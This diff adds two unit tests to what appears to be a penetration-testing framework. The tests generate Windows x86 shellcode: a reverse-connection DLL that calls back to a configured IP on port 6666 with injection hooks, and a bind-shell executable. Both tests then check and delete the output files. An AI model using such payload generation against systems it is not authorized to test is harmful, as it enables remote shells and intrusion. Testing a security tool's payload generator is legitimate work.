@@ -70,6 +70,42 @@ class TestCase(unittest.TestCase):
         self.assertTrue(os.path.exists(filepath))
         os.unlink(filepath)
 
+    def test_win_x86_dll(self):
+        s = OSShellcodes(OS.WINDOWS, OS_ARCH.X86, self.connect_back_ip, 6666, self.bad_chars)
+        filename = 'osshell_x86_dll'
+        filepath = os.path.join(paths.POCSUITE_TMP_PATH, filename) + '.dll'
+        s.create_shellcode(
+            SHELLCODE_CONNECTION.REVERSE,
+            encode='',
+            make_exe=0,
+            debug=0,
+            filename=filename,
+            dll_inj_funcs=['pcap_close', 'pcap_dump'],
+        )
+        try:
+            self.assertTrue(os.path.exists(filepath))
+            self.assertEqual(os.path.normpath(filepath), s.get_dll_path())
+        finally:
+            if os.path.exists(filepath):
+                os.unlink(filepath)
+
+    def test_get_exe_path(self):
+        s = OSShellcodes(OS.WINDOWS, OS_ARCH.X86, self.connect_back_ip, 6666, self.bad_chars)
+        filename = 'osshell_x86_exe_path'
+        filepath = os.path.join(paths.POCSUITE_TMP_PATH, filename) + '.exe'
+        s.create_shellcode(
+            SHELLCODE_CONNECTION.BIND,
+            encode='',
+            make_exe=1,
+            debug=0,
+            filename=filename,
+        )
+        try:
+            self.assertEqual(os.path.normpath(filepath), s.get_exe_path())
+        finally:
+            if os.path.exists(filepath):
+                os.unlink(filepath)
+
     def test_win_x64_bind(self):
         pass
 
